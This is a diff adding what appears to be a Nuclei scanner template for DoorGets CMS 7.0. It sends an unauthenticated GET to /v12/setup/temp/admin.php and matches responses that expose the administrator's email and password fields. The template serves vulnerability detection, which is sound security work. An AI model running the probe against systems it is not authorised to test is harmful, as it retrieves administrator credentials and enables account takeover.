@@ -1,0 +1,37 @@
+id: doorgets-info-disclosure
+name: DoorGets CMS v7.0 - Information Disclosure
+author: r3Y3r53
+severity: high
+description: doorGets 7.0 has a sensitive information disclosure vulnerability in /setup/temp/admin.php. A remote unauthenticated attacker could exploit this vulnerability to obtain administrator's password.
+tags:
+- doorgets
+- cms
+- packetstorm
+- disclosure
+- vuln
+- nuclei
+references:
+- https://packetstormsecurity.com/files/174236/DoorGets-CMS-7.0-Information-Disclosure.html
+- https://sourceforge.net/projects/doorgets-cms/files/latest/download?source=directory
+info:
+  imported-from: nuclei
+requests:
+- method: GET
+  path:
+  - /v12/setup/temp/admin.php
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: word
+    condition: and
+    words:
+    - :"email";
+    - :"password";
+  - type: word
+    part: header
+    words:
+    - text/html
+    case-insensitive: true
+  - type: status
+    status:
+    - 200
